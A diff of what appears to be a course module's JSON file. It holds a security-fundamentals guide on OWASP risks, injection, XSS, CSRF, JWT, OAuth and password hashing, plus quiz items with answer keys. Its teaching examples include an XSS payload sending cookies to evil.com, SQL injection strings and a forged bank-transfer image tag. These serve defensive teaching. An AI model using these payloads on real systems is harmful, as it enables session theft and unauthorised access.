@@ -7,7 +7,7 @@
   "prereqs": [
     "git-fundamentals"
   ],
-  "guide": "# Security Fundamentals\n\n## Why Security Matters (Even for Backend Devs)\n\nIn 2021, a Log4Shell vulnerability in a Java logging library allowed attackers to run\narbitrary code on millions of servers worldwide. The fix needed one line — but developers\nwho didn't understand the attack couldn't recognise it fast enough.\n\nSecurity is not a separate team's job. Every developer writes code that touches user data,\nhandles authentication, and processes untrusted input. Understanding the most common attacks\nis the difference between shipping safe software and shipping a ticking bomb.\n\n```\nAttacker mindset vs Developer mindset:\n\nDeveloper: 'The user enters their email in this form field.'\nAttacker:  'What if I enter: admin@site.com\\'--  ?'\n           (SQL injection that bypasses login!)\n\nDeveloper: 'We store passwords in the database.'\nAttacker:  'Are they hashed? Which algorithm? Can I reverse them?'\n\nSecurity = thinking like an attacker while building like a developer.\n```\n\n---\n\n## OWASP Top 10 — The Most Common Web Vulnerabilities\n\nOWASP (Open Web Application Security Project) publishes a list of the top 10 most\ncritical web security risks. Every developer should know all 10.\n\n```\n+----+--------------------------------+------------------------------------------+\n| #  | Vulnerability                  | One-line description                     |\n+----+--------------------------------+------------------------------------------+\n| A1 | Broken Access Control          | Users doing things they shouldn't        |\n| A2 | Cryptographic Failures         | Weak/missing encryption of sensitive data|\n| A3 | Injection (SQL, NoSQL, OS)     | Untrusted data interpreted as commands   |\n| A4 | Insecure Design                | Missing threat modelling, bad patterns   |\n| A5 | Security Misconfiguration      | Default passwords, open cloud buckets    |\n| A6 | Vulnerable Components          | Old libraries with known CVEs            |\n| A7 | Auth Failures                  | Weak passwords, session fixation         |\n| A8 | Software & Data Integrity      | Unsigned updates, compromised CI/CD      |\n| A9 | Logging & Monitoring Failures  | Can't detect or respond to breaches      |\n| A10| SSRF                           | Server makes requests to internal systems|\n+----+--------------------------------+------------------------------------------+\n```\n\n---\n\n## SQL Injection — The Classic Attack\n\nSQL injection happens when user input is concatenated directly into a SQL query.\n\n```\nVULNERABLE CODE (Java):\n  String query = \"SELECT * FROM users WHERE email='\" + email + \"' AND password='\" + pass + \"'\";\n\nAttacker enters email:    admin@site.com'--\nResulting query:          SELECT * FROM users WHERE email='admin@site.com'--' AND password='...'\n                          -- is a SQL comment. Everything after it is IGNORED.\n                          Attack logs in as admin without the password!\n\nEven worse — attacker enters: ' OR '1'='1\n  SELECT * FROM users WHERE email='' OR '1'='1' AND password=''\n  '1'='1' is ALWAYS true. Returns ALL users. Attacker picks first (usually admin).\n\nFIX — Parameterised queries / Prepared statements:\n  // Java\n  PreparedStatement stmt = conn.prepareStatement(\n      \"SELECT * FROM users WHERE email=? AND password=?\");\n  stmt.setString(1, email);\n  stmt.setString(2, password);\n  // Parameters are NEVER interpreted as SQL — they're data only.\n\n  // Spring Data JPA — automatic parameterization:\n  @Query(\"SELECT u FROM User u WHERE u.email = :email\")\n  Optional<User> findByEmail(@Param(\"email\") String email);\n```\n\n**Rule: NEVER concatenate user input into SQL. Always use parameterised queries.**\n\n---\n\n## XSS — Cross-Site Scripting\n\nXSS happens when your app renders untrusted user content as HTML — allowing attackers\nto inject JavaScript that runs in other users' browsers.\n\n```\nSCENARIO: Comments section\n\nAttacker posts comment:\n  <script>document.location='https://evil.com/steal?c='+document.cookie</script>\n\nVulnerable app renders it as HTML:\n  <div class='comment'>\n    <script>document.location='https://evil.com/steal?c='+document.cookie</script>\n  </div>\n\nEvery other user who views this comment gets their session cookie stolen!\nAttacker can now log in AS those users.\n\nTypes:\n  Stored XSS:   Malicious script saved in DB, served to all visitors (worst)\n  Reflected XSS: Script in URL parameter, reflected back in response\n  DOM XSS:      Client-side code writes attacker data to DOM without sanitisation\n\nFIXES:\n  1. Escape output — convert < to &lt;, > to &gt; before rendering\n  2. React/Angular escape by default (use dangerouslySetInnerHTML/[innerHTML] carefully!)\n  3. Content Security Policy header — browser refuses to run inline scripts\n  4. HttpOnly cookies — JS can't read them even if XSS succeeds\n\nCSP header example:\n  Content-Security-Policy: default-src 'self'; script-src 'self' 'nonce-abc123'\n  // Only scripts from same origin OR with matching nonce run\n```\n\n---\n\n## CSRF — Cross-Site Request Forgery\n\n```\nSCENARIO: You are logged into your bank. bank.com sets a session cookie.\n\nWhile still logged in, you visit evil.com which has:\n  <img src='https://bank.com/transfer?to=attacker&amount=10000'>\n\nYour browser sees an img tag, tries to load the URL.\nIt automatically includes your bank.com session cookie.\nBank receives the request — it looks legitimate (valid session cookie).\nMoney transferred to attacker. You did nothing wrong.\n\nFIXES:\n  1. CSRF tokens — unique random token per form, verified server-side\n     <input type='hidden' name='_csrf' value='a8f3...'>\n     POST /transfer sends this token; server validates it matches session\n\n  2. SameSite cookies (modern fix):\n     Set-Cookie: sessionId=abc; SameSite=Strict\n     // Cookie NOT sent on cross-site requests. CSRF impossible.\n     SameSite=Lax (default): sent on top-level navigation (links), not sub-requests\n     SameSite=Strict: never sent cross-site\n\n  3. Check Origin/Referer header — reject requests from unexpected origins\n\nSpring Security adds CSRF protection automatically.\nDisable only for stateless APIs that use JWT (not cookies).\n```\n\n---\n\n## JWT — JSON Web Tokens\n\n```\nJWT is a compact, self-contained token for stateless authentication.\n\nStructure (3 base64-encoded parts separated by dots):\n  header.payload.signature\n\nExample (decoded):\n  Header:  { alg: 'HS256', typ: 'JWT' }\n  Payload: { sub: 'user123', role: 'admin', exp: 1714000000, iat: 1713990000 }\n  Signature: HMACSHA256(base64(header) + '.' + base64(payload), secretKey)\n\nHow it works:\n  1. User logs in with email/password\n  2. Server verifies credentials, creates JWT signed with secret key\n  3. JWT returned to client (stored in memory or HttpOnly cookie)\n  4. Every subsequent request includes JWT in Authorization header:\n     Authorization: Bearer eyJhbGciOiJIUzI1NiJ9...\n  5. Server verifies signature — no DB lookup needed (stateless!)\n\nVerify means:\n  Server recomputes signature with its secret key.\n  If it matches the signature in the token: token is authentic.\n  If someone tampers with the payload (changes role to 'admin'): signature fails.\n\nCRITICAL RULES:\n  - NEVER store JWT in localStorage (XSS can steal it)\n  - Store in HttpOnly cookie (JS cannot access it)\n  - Set short expiry (15 min access token) + refresh token (7 days)\n  - Use asymmetric keys (RS256) so services can verify without sharing secret\n  - Validate exp, iat, iss, aud claims\n\nJWT vs Session:\n  Session:    Stateful — server stores session, checks DB on every request\n  JWT:        Stateless — token is self-contained, no DB lookup needed\n  JWT scales: many servers can verify without shared session store\n  JWT risk:   Can't invalidate before expiry (logout doesn't destroy token)\n              Mitigate with short expiry + refresh token rotation\n```\n\n---\n\n## OAuth 2.0 — Delegated Authorization\n\n```\nPROBLEM: You use a 3rd party app (Trello) and want it to read your Google Calendar.\n  BAD approach: give Trello your Google password (now Trello has your password!)\n  GOOD approach: OAuth 2.0\n\nOAuth 2.0 flow (Authorization Code):\n\n  1. Trello redirects you to Google:\n     https://accounts.google.com/o/oauth2/v2/auth\n       ?client_id=trello-client-id\n       &redirect_uri=https://trello.com/callback\n       &scope=calendar.read\n       &response_type=code\n       &state=random-csrf-token\n\n  2. You log in to Google and consent to 'Trello wants to read Calendar'\n\n  3. Google redirects back to Trello with a short-lived authorization CODE:\n     https://trello.com/callback?code=4/abc123&state=random-csrf-token\n\n  4. Trello's backend exchanges code for access_token (secret exchange, server-to-server):\n     POST https://oauth2.googleapis.com/token\n     { code: '4/abc123', client_id: ..., client_secret: ..., grant_type: 'authorization_code' }\n     Response: { access_token: 'ya29...', expires_in: 3600, refresh_token: '...' }\n\n  5. Trello uses access_token to call Google Calendar API on your behalf\n\nKey points:\n  - Trello NEVER sees your Google password\n  - Access token is scoped (only calendar.read, not gmail, drive)\n  - Access token expires (usually 1 hour)\n  - Refresh token gets new access tokens without you re-logging in\n```\n\n---\n\n## Password Storage\n\n```\nWRONG (never do):     Store plain text password        MD5/SHA1 hash (fast = crackable)\n\nRIGHT:                bcrypt / Argon2 / scrypt\n\nWhy bcrypt?\n  bcrypt is INTENTIONALLY SLOW. Each check takes ~100ms.\n  For users: 100ms is imperceptible.\n  For attackers brute-forcing: 100ms per guess = 10 guesses/second.\n  SHA1: billions of guesses per second on a GPU.\n  bcrypt: 10,000 guesses per second. Makes brute force 100,000x harder.\n\n  bcrypt hash includes the salt automatically:\n  $2a$12$N9qo8uLOickgx2ZMRZoMyeIjZAgcfl7p92ldGxad68LJZdL17lhWy\n   ^^  ^^ ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^\n   alg cost            salt + hash (combined)\n  cost 12 = 2^12 = 4096 rounds\n\nJava Spring Security:\n  PasswordEncoder encoder = new BCryptPasswordEncoder(12);\n  String hash = encoder.encode(rawPassword);\n  boolean match = encoder.matches(rawPassword, storedHash);\n```\n\n---\n\n## HTTPS and TLS\n\n```\nHTTP:  Plain text. Anything between you and server can read it.\nHTTPS: Encrypted using TLS (Transport Layer Security).\n\nTLS Handshake (simplified):\n  1. Client: 'Hello, I support TLS 1.3, here are my cipher suites'\n  2. Server: 'I choose AES-256. Here is my certificate (public key).'\n  3. Client: verifies certificate against trusted CAs\n  4. Client: generates random session key, encrypts with server's public key\n  5. Server: decrypts with private key. Now both have same session key.\n  6. All subsequent communication encrypted with symmetric session key.\n\nCertificate: proves you're really talking to bank.com (not an impersonator)\n  Signed by a trusted Certificate Authority (Let's Encrypt, DigiCert)\n  Browser has list of trusted CAs built in\n\nHTTPS requirements for developers:\n  - Always HTTPS in production (never HTTP for sensitive data)\n  - HSTS header: Strict-Transport-Security: max-age=31536000; includeSubDomains\n    (tells browser: ONLY use HTTPS for this domain for 1 year)\n  - Redirect HTTP to HTTPS at load balancer/nginx\n  - Don't log sensitive data (passwords, tokens, card numbers)\n```\n\n---\n\n## Security Headers Cheatsheet\n\n```\nHeader                          Purpose\n──────────────────────────────────────────────────────────────────────────\nContent-Security-Policy         Control which scripts/styles/images load\nStrict-Transport-Security       Force HTTPS for N seconds\nX-Frame-Options: DENY           Prevent clickjacking (embedding in iframe)\nX-Content-Type-Options: nosniff Browser must use declared content-type\nReferrer-Policy: no-referrer    Don't send full URL as referer\nPermissions-Policy              Disable camera/mic/geolocation\n```\n\n---\n\n## Mind Map\n\n```\nSECURITY FUNDAMENTALS\n|\n+-- OWASP TOP 10\n|   +-- A1: Broken Access Control\n|   +-- A3: Injection (SQL, XSS)\n|   +-- A7: Auth Failures\n|\n+-- INJECTION ATTACKS\n|   +-- SQL Injection -> parameterised queries\n|   +-- XSS          -> escape output, CSP, HttpOnly\n|   +-- CSRF          -> SameSite cookies, CSRF tokens\n|\n+-- AUTHENTICATION\n|   +-- JWT (stateless) vs Session (stateful)\n|   +-- OAuth 2.0 (delegated auth)\n|   +-- bcrypt password hashing\n|\n+-- TRANSPORT\n|   +-- HTTPS / TLS\n|   +-- HSTS\n|   +-- Security headers\n|\n+-- SECURE CODING RULES\n    +-- Never trust user input\n    +-- Parameterise all queries\n    +-- HttpOnly + SameSite cookies\n    +-- Short-lived tokens\n    +-- Principle of least privilege\n```\n\n---\n\n## How Security Connects to Other Topics\n\n- **Docker/K8s**: Run containers as non-root. Security contexts, secrets management.\n- **AWS**: IAM least privilege, S3 bucket policies, VPC security groups, KMS encryption.\n- **CI/CD**: Pipeline secrets must not be in code. Secret scanning, SAST tools.\n- **APIs/REST**: Always validate input, authenticate all endpoints, rate-limit.\n- **Databases**: Parameterised queries, encryption at rest, minimal DB user privileges.\n\n---\n\n## References and Further Learning\n\n### Videos\n- **Web Security in 100 Seconds + Full Course** by Fireship:\n  https://www.youtube.com/watch?v=iXSCFuXMgjg\n- **OWASP Top 10 Explained** by David Bombal:\n  https://www.youtube.com/watch?v=YqoxSzDzIG8\n\n### Articles\n- **OWASP Top 10**: https://owasp.org/www-project-top-ten/\n- **PortSwigger Web Security Academy** (free, hands-on labs): https://portswigger.net/web-security\n- **JWT.io** — decode and inspect JWTs: https://jwt.io\n\n### Practice\n- **DVWA** (Deliberately Vulnerable Web App): https://dvwa.co.uk/ — practice SQL injection, XSS safely\n- **PortSwigger labs** — browser-based labs, no setup needed",
+  "guide": "# Security Fundamentals\n\n## Why Security Matters (Even for Backend Devs)\n\nIn 2021, a Log4Shell vulnerability in a Java logging library allowed attackers to run\narbitrary code on millions of servers worldwide. The fix needed one line \u2014 but developers\nwho didn't understand the attack couldn't recognise it fast enough.\n\nSecurity is not a separate team's job. Every developer writes code that touches user data,\nhandles authentication, and processes untrusted input. Understanding the most common attacks\nis the difference between shipping safe software and shipping a ticking bomb.\n\n```\nAttacker mindset vs Developer mindset:\n\nDeveloper: 'The user enters their email in this form field.'\nAttacker:  'What if I enter: admin@site.com\\'--  ?'\n           (SQL injection that bypasses login!)\n\nDeveloper: 'We store passwords in the database.'\nAttacker:  'Are they hashed? Which algorithm? Can I reverse them?'\n\nSecurity = thinking like an attacker while building like a developer.\n```\n\n---\n\n## OWASP Top 10 \u2014 The Most Common Web Vulnerabilities\n\nOWASP (Open Web Application Security Project) publishes a list of the top 10 most\ncritical web security risks. Every developer should know all 10.\n\n```\n+----+--------------------------------+------------------------------------------+\n| #  | Vulnerability                  | One-line description                     |\n+----+--------------------------------+------------------------------------------+\n| A1 | Broken Access Control          | Users doing things they shouldn't        |\n| A2 | Cryptographic Failures         | Weak/missing encryption of sensitive data|\n| A3 | Injection (SQL, NoSQL, OS)     | Untrusted data interpreted as commands   |\n| A4 | Insecure Design                | Missing threat modelling, bad patterns   |\n| A5 | Security Misconfiguration      | Default passwords, open cloud buckets    |\n| A6 | Vulnerable Components          | Old libraries with known CVEs            |\n| A7 | Auth Failures                  | Weak passwords, session fixation         |\n| A8 | Software & Data Integrity      | Unsigned updates, compromised CI/CD      |\n| A9 | Logging & Monitoring Failures  | Can't detect or respond to breaches      |\n| A10| SSRF                           | Server makes requests to internal systems|\n+----+--------------------------------+------------------------------------------+\n```\n\n---\n\n## SQL Injection \u2014 The Classic Attack\n\nSQL injection happens when user input is concatenated directly into a SQL query.\n\n```\nVULNERABLE CODE (Java):\n  String query = \"SELECT * FROM users WHERE email='\" + email + \"' AND password='\" + pass + \"'\";\n\nAttacker enters email:    admin@site.com'--\nResulting query:          SELECT * FROM users WHERE email='admin@site.com'--' AND password='...'\n                          -- is a SQL comment. Everything after it is IGNORED.\n                          Attack logs in as admin without the password!\n\nEven worse \u2014 attacker enters: ' OR '1'='1\n  SELECT * FROM users WHERE email='' OR '1'='1' AND password=''\n  '1'='1' is ALWAYS true. Returns ALL users. Attacker picks first (usually admin).\n\nFIX \u2014 Parameterised queries / Prepared statements:\n  // Java\n  PreparedStatement stmt = conn.prepareStatement(\n      \"SELECT * FROM users WHERE email=? AND password=?\");\n  stmt.setString(1, email);\n  stmt.setString(2, password);\n  // Parameters are NEVER interpreted as SQL \u2014 they're data only.\n\n  // Spring Data JPA \u2014 automatic parameterization:\n  @Query(\"SELECT u FROM User u WHERE u.email = :email\")\n  Optional<User> findByEmail(@Param(\"email\") String email);\n```\n\n**Rule: NEVER concatenate user input into SQL. Always use parameterised queries.**\n\n---\n\n## XSS \u2014 Cross-Site Scripting\n\nXSS happens when your app renders untrusted user content as HTML \u2014 allowing attackers\nto inject JavaScript that runs in other users' browsers.\n\n```\nSCENARIO: Comments section\n\nAttacker posts comment:\n  <script>document.location='https://evil.com/steal?c='+document.cookie</script>\n\nVulnerable app renders it as HTML:\n  <div class='comment'>\n    <script>document.location='https://evil.com/steal?c='+document.cookie</script>\n  </div>\n\nEvery other user who views this comment gets their session cookie stolen!\nAttacker can now log in AS those users.\n\nTypes:\n  Stored XSS:   Malicious script saved in DB, served to all visitors (worst)\n  Reflected XSS: Script in URL parameter, reflected back in response\n  DOM XSS:      Client-side code writes attacker data to DOM without sanitisation\n\nFIXES:\n  1. Escape output \u2014 convert < to &lt;, > to &gt; before rendering\n  2. React/Angular escape by default (use dangerouslySetInnerHTML/[innerHTML] carefully!)\n  3. Content Security Policy header \u2014 browser refuses to run inline scripts\n  4. HttpOnly cookies \u2014 JS can't read them even if XSS succeeds\n\nCSP header example:\n  Content-Security-Policy: default-src 'self'; script-src 'self' 'nonce-abc123'\n  // Only scripts from same origin OR with matching nonce run\n```\n\n---\n\n## CSRF \u2014 Cross-Site Request Forgery\n\n```\nSCENARIO: You are logged into your bank. bank.com sets a session cookie.\n\nWhile still logged in, you visit evil.com which has:\n  <img src='https://bank.com/transfer?to=attacker&amount=10000'>\n\nYour browser sees an img tag, tries to load the URL.\nIt automatically includes your bank.com session cookie.\nBank receives the request \u2014 it looks legitimate (valid session cookie).\nMoney transferred to attacker. You did nothing wrong.\n\nFIXES:\n  1. CSRF tokens \u2014 unique random token per form, verified server-side\n     <input type='hidden' name='_csrf' value='a8f3...'>\n     POST /transfer sends this token; server validates it matches session\n\n  2. SameSite cookies (modern fix):\n     Set-Cookie: sessionId=abc; SameSite=Strict\n     // Cookie NOT sent on cross-site requests. CSRF impossible.\n     SameSite=Lax (default): sent on top-level navigation (links), not sub-requests\n     SameSite=Strict: never sent cross-site\n\n  3. Check Origin/Referer header \u2014 reject requests from unexpected origins\n\nSpring Security adds CSRF protection automatically.\nDisable only for stateless APIs that use JWT (not cookies).\n```\n\n---\n\n## JWT \u2014 JSON Web Tokens\n\n```\nJWT is a compact, self-contained token for stateless authentication.\n\nStructure (3 base64-encoded parts separated by dots):\n  header.payload.signature\n\nExample (decoded):\n  Header:  { alg: 'HS256', typ: 'JWT' }\n  Payload: { sub: 'user123', role: 'admin', exp: 1714000000, iat: 1713990000 }\n  Signature: HMACSHA256(base64(header) + '.' + base64(payload), secretKey)\n\nHow it works:\n  1. User logs in with email/password\n  2. Server verifies credentials, creates JWT signed with secret key\n  3. JWT returned to client (stored in memory or HttpOnly cookie)\n  4. Every subsequent request includes JWT in Authorization header:\n     Authorization: Bearer eyJhbGciOiJIUzI1NiJ9...\n  5. Server verifies signature \u2014 no DB lookup needed (stateless!)\n\nVerify means:\n  Server recomputes signature with its secret key.\n  If it matches the signature in the token: token is authentic.\n  If someone tampers with the payload (changes role to 'admin'): signature fails.\n\nCRITICAL RULES:\n  - NEVER store JWT in localStorage (XSS can steal it)\n  - Store in HttpOnly cookie (JS cannot access it)\n  - Set short expiry (15 min access token) + refresh token (7 days)\n  - Use asymmetric keys (RS256) so services can verify without sharing secret\n  - Validate exp, iat, iss, aud claims\n\nJWT vs Session:\n  Session:    Stateful \u2014 server stores session, checks DB on every request\n  JWT:        Stateless \u2014 token is self-contained, no DB lookup needed\n  JWT scales: many servers can verify without shared session store\n  JWT risk:   Can't invalidate before expiry (logout doesn't destroy token)\n              Mitigate with short expiry + refresh token rotation\n```\n\n---\n\n## OAuth 2.0 \u2014 Delegated Authorization\n\n```\nPROBLEM: You use a 3rd party app (Trello) and want it to read your Google Calendar.\n  BAD approach: give Trello your Google password (now Trello has your password!)\n  GOOD approach: OAuth 2.0\n\nOAuth 2.0 flow (Authorization Code):\n\n  1. Trello redirects you to Google:\n     https://accounts.google.com/o/oauth2/v2/auth\n       ?client_id=trello-client-id\n       &redirect_uri=https://trello.com/callback\n       &scope=calendar.read\n       &response_type=code\n       &state=random-csrf-token\n\n  2. You log in to Google and consent to 'Trello wants to read Calendar'\n\n  3. Google redirects back to Trello with a short-lived authorization CODE:\n     https://trello.com/callback?code=4/abc123&state=random-csrf-token\n\n  4. Trello's backend exchanges code for access_token (secret exchange, server-to-server):\n     POST https://oauth2.googleapis.com/token\n     { code: '4/abc123', client_id: ..., client_secret: ..., grant_type: 'authorization_code' }\n     Response: { access_token: 'ya29...', expires_in: 3600, refresh_token: '...' }\n\n  5. Trello uses access_token to call Google Calendar API on your behalf\n\nKey points:\n  - Trello NEVER sees your Google password\n  - Access token is scoped (only calendar.read, not gmail, drive)\n  - Access token expires (usually 1 hour)\n  - Refresh token gets new access tokens without you re-logging in\n```\n\n---\n\n## Password Storage\n\n```\nWRONG (never do):     Store plain text password        MD5/SHA1 hash (fast = crackable)\n\nRIGHT:                bcrypt / Argon2 / scrypt\n\nWhy bcrypt?\n  bcrypt is INTENTIONALLY SLOW. Each check takes ~100ms.\n  For users: 100ms is imperceptible.\n  For attackers brute-forcing: 100ms per guess = 10 guesses/second.\n  SHA1: billions of guesses per second on a GPU.\n  bcrypt: 10,000 guesses per second. Makes brute force 100,000x harder.\n\n  bcrypt hash includes the salt automatically:\n  $2a$12$N9qo8uLOickgx2ZMRZoMyeIjZAgcfl7p92ldGxad68LJZdL17lhWy\n   ^^  ^^ ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^\n   alg cost            salt + hash (combined)\n  cost 12 = 2^12 = 4096 rounds\n\nJava Spring Security:\n  PasswordEncoder encoder = new BCryptPasswordEncoder(12);\n  String hash = encoder.encode(rawPassword);\n  boolean match = encoder.matches(rawPassword, storedHash);\n```\n\n---\n\n## HTTPS and TLS\n\n```\nHTTP:  Plain text. Anything between you and server can read it.\nHTTPS: Encrypted using TLS (Transport Layer Security).\n\nTLS Handshake (simplified):\n  1. Client: 'Hello, I support TLS 1.3, here are my cipher suites'\n  2. Server: 'I choose AES-256. Here is my certificate (public key).'\n  3. Client: verifies certificate against trusted CAs\n  4. Client: generates random session key, encrypts with server's public key\n  5. Server: decrypts with private key. Now both have same session key.\n  6. All subsequent communication encrypted with symmetric session key.\n\nCertificate: proves you're really talking to bank.com (not an impersonator)\n  Signed by a trusted Certificate Authority (Let's Encrypt, DigiCert)\n  Browser has list of trusted CAs built in\n\nHTTPS requirements for developers:\n  - Always HTTPS in production (never HTTP for sensitive data)\n  - HSTS header: Strict-Transport-Security: max-age=31536000; includeSubDomains\n    (tells browser: ONLY use HTTPS for this domain for 1 year)\n  - Redirect HTTP to HTTPS at load balancer/nginx\n  - Don't log sensitive data (passwords, tokens, card numbers)\n```\n\n---\n\n## Security Headers Cheatsheet\n\n```\nHeader                          Purpose\n\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\nContent-Security-Policy         Control which scripts/styles/images load\nStrict-Transport-Security       Force HTTPS for N seconds\nX-Frame-Options: DENY           Prevent clickjacking (embedding in iframe)\nX-Content-Type-Options: nosniff Browser must use declared content-type\nReferrer-Policy: no-referrer    Don't send full URL as referer\nPermissions-Policy              Disable camera/mic/geolocation\n```\n\n---\n\n## Mind Map\n\n```\nSECURITY FUNDAMENTALS\n|\n+-- OWASP TOP 10\n|   +-- A1: Broken Access Control\n|   +-- A3: Injection (SQL, XSS)\n|   +-- A7: Auth Failures\n|\n+-- INJECTION ATTACKS\n|   +-- SQL Injection -> parameterised queries\n|   +-- XSS          -> escape output, CSP, HttpOnly\n|   +-- CSRF          -> SameSite cookies, CSRF tokens\n|\n+-- AUTHENTICATION\n|   +-- JWT (stateless) vs Session (stateful)\n|   +-- OAuth 2.0 (delegated auth)\n|   +-- bcrypt password hashing\n|\n+-- TRANSPORT\n|   +-- HTTPS / TLS\n|   +-- HSTS\n|   +-- Security headers\n|\n+-- SECURE CODING RULES\n    +-- Never trust user input\n    +-- Parameterise all queries\n    +-- HttpOnly + SameSite cookies\n    +-- Short-lived tokens\n    +-- Principle of least privilege\n```\n\n---\n\n## How Security Connects to Other Topics\n\n- **Docker/K8s**: Run containers as non-root. Security contexts, secrets management.\n- **AWS**: IAM least privilege, S3 bucket policies, VPC security groups, KMS encryption.\n- **CI/CD**: Pipeline secrets must not be in code. Secret scanning, SAST tools.\n- **APIs/REST**: Always validate input, authenticate all endpoints, rate-limit.\n- **Databases**: Parameterised queries, encryption at rest, minimal DB user privileges.\n\n---\n\n## References and Further Learning\n\n### Videos\n- **Web Security in 100 Seconds + Full Course** by Fireship:\n  https://www.youtube.com/watch?v=iXSCFuXMgjg\n- **OWASP Top 10 Explained** by David Bombal:\n  https://www.youtube.com/watch?v=YqoxSzDzIG8\n\n### Articles\n- **OWASP Top 10**: https://owasp.org/www-project-top-ten/\n- **PortSwigger Web Security Academy** (free, hands-on labs): https://portswigger.net/web-security\n- **JWT.io** \u2014 decode and inspect JWTs: https://jwt.io\n\n### Practice\n- **DVWA** (Deliberately Vulnerable Web App): https://dvwa.co.uk/ \u2014 practice SQL injection, XSS safely\n- **PortSwigger labs** \u2014 browser-based labs, no setup needed",
   "questions": [
     {
       "id": "sec-q1",
@@ -20,7 +20,7 @@
         "A5: Security Misconfiguration"
       ],
       "answerIndex": 1,
-      "explanation": "Injection (A3) covers all cases where untrusted data is sent to an interpreter as part of a command or query — SQL, NoSQL, OS commands, LDAP, XSS.",
+      "explanation": "Injection (A3) covers all cases where untrusted data is sent to an interpreter as part of a command or query \u2014 SQL, NoSQL, OS commands, LDAP, XSS.",
       "tags": [
         "owasp",
         "injection"
@@ -37,7 +37,7 @@
         "The ' is escaped automatically"
       ],
       "answerIndex": 1,
-      "explanation": "-- is a SQL comment. Everything after it is ignored. The query becomes: SELECT * FROM users WHERE email='admin' — password check bypassed. Fix: use parameterised queries.",
+      "explanation": "-- is a SQL comment. Everything after it is ignored. The query becomes: SELECT * FROM users WHERE email='admin' \u2014 password check bypassed. Fix: use parameterised queries.",
       "tags": [
         "sql-injection",
         "injection"
@@ -50,11 +50,11 @@
       "choices": [
         "Validate input client-side",
         "Escape special characters manually",
-        "Use parameterised queries / prepared statements — user input is never interpreted as SQL",
+        "Use parameterised queries / prepared statements \u2014 user input is never interpreted as SQL",
         "Use stored procedures only"
       ],
       "answerIndex": 2,
-      "explanation": "Parameterised queries separate code from data. The parameter placeholder (?) is never treated as SQL — it's always data. This fundamentally prevents SQL injection regardless of input content.",
+      "explanation": "Parameterised queries separate code from data. The parameter placeholder (?) is never treated as SQL \u2014 it's always data. This fundamentally prevents SQL injection regardless of input content.",
       "tags": [
         "sql-injection",
         "fix"
@@ -71,7 +71,7 @@
         "They are identical"
       ],
       "answerIndex": 1,
-      "explanation": "Stored XSS persists — one injection poisons all visitors. Reflected XSS needs the victim to click a crafted URL. Both are serious but stored XSS has higher blast radius.",
+      "explanation": "Stored XSS persists \u2014 one injection poisons all visitors. Reflected XSS needs the victim to click a crafted URL. Both are serious but stored XSS has higher blast radius.",
       "tags": [
         "xss",
         "types"
@@ -83,7 +83,7 @@
       "prompt": "Why should session cookies use HttpOnly flag?",
       "choices": [
         "Makes cookies persist longer",
-        "Prevents JavaScript from reading the cookie — even if XSS succeeds, attacker JS cannot steal the session token",
+        "Prevents JavaScript from reading the cookie \u2014 even if XSS succeeds, attacker JS cannot steal the session token",
         "Encrypts the cookie value",
         "HttpOnly makes it work on HTTP"
       ],
@@ -101,7 +101,7 @@
       "prompt": "What is CSRF and what does SameSite=Strict cookie attribute do?",
       "choices": [
         "CSRF is Cross-Site Scripting; SameSite blocks all cookies",
-        "CSRF is Cross-Site Request Forgery — tricking your browser into making requests to another site using your existing cookies. SameSite=Strict prevents the browser from sending cookies on any cross-site request.",
+        "CSRF is Cross-Site Request Forgery \u2014 tricking your browser into making requests to another site using your existing cookies. SameSite=Strict prevents the browser from sending cookies on any cross-site request.",
         "CSRF is a clickjacking attack; SameSite prevents iframes",
         "CSRF is a SQL attack; SameSite has no relation"
       ],
@@ -117,8 +117,8 @@
       "type": "mcq",
       "prompt": "A JWT payload contains { role: 'user' }. Attacker changes it to { role: 'admin' } and sends the modified token. What happens?",
       "choices": [
-        "Server accepts it — role is now admin",
-        "Server rejects it — signature verification fails because payload was tampered",
+        "Server accepts it \u2014 role is now admin",
+        "Server rejects it \u2014 signature verification fails because payload was tampered",
         "Server silently ignores role changes",
         "Server logs a warning but proceeds"
       ],
@@ -135,12 +135,12 @@
       "prompt": "Why is storing JWT in localStorage dangerous?",
       "choices": [
         "localStorage is too slow",
-        "Any JavaScript on the page (including injected XSS scripts) can read localStorage — token stolen via document.cookie-equivalent",
+        "Any JavaScript on the page (including injected XSS scripts) can read localStorage \u2014 token stolen via document.cookie-equivalent",
         "localStorage is not persistent",
         "CORS blocks localStorage JWT"
       ],
       "answerIndex": 1,
-      "explanation": "localStorage is accessible by any JS on the page. XSS attack: inject one script that reads localStorage and sends it to evil.com. Token stolen. Use HttpOnly cookie — JS cannot access it.",
+      "explanation": "localStorage is accessible by any JS on the page. XSS attack: inject one script that reads localStorage and sends it to evil.com. Token stolen. Use HttpOnly cookie \u2014 JS cannot access it.",
       "tags": [
         "jwt",
         "xss",
@@ -170,12 +170,12 @@
       "prompt": "Why does bcrypt include a salt in the stored hash?",
       "choices": [
         "To make the hash longer",
-        "A random salt means identical passwords produce different hashes — prevents rainbow table attacks and shows if two users have same password",
+        "A random salt means identical passwords produce different hashes \u2014 prevents rainbow table attacks and shows if two users have same password",
         "To speed up verification",
         "For base64 encoding"
       ],
       "answerIndex": 1,
-      "explanation": "Without salt: everyone with password 'abc123' has the same hash. An attacker with a rainbow table (precomputed hash→password mapping) cracks all 'abc123' users at once. Salt makes every hash unique — rainbow tables useless.",
+      "explanation": "Without salt: everyone with password 'abc123' has the same hash. An attacker with a rainbow table (precomputed hash\u2192password mapping) cracks all 'abc123' users at once. Salt makes every hash unique \u2014 rainbow tables useless.",
       "tags": [
         "passwords",
         "hashing"
@@ -187,7 +187,7 @@
       "prompt": "What is the Principle of Least Privilege?",
       "choices": [
         "Use the minimum version of software",
-        "Every user/service/process should have only the permissions it actually needs to function — nothing extra",
+        "Every user/service/process should have only the permissions it actually needs to function \u2014 nothing extra",
         "Admins should have no privileges",
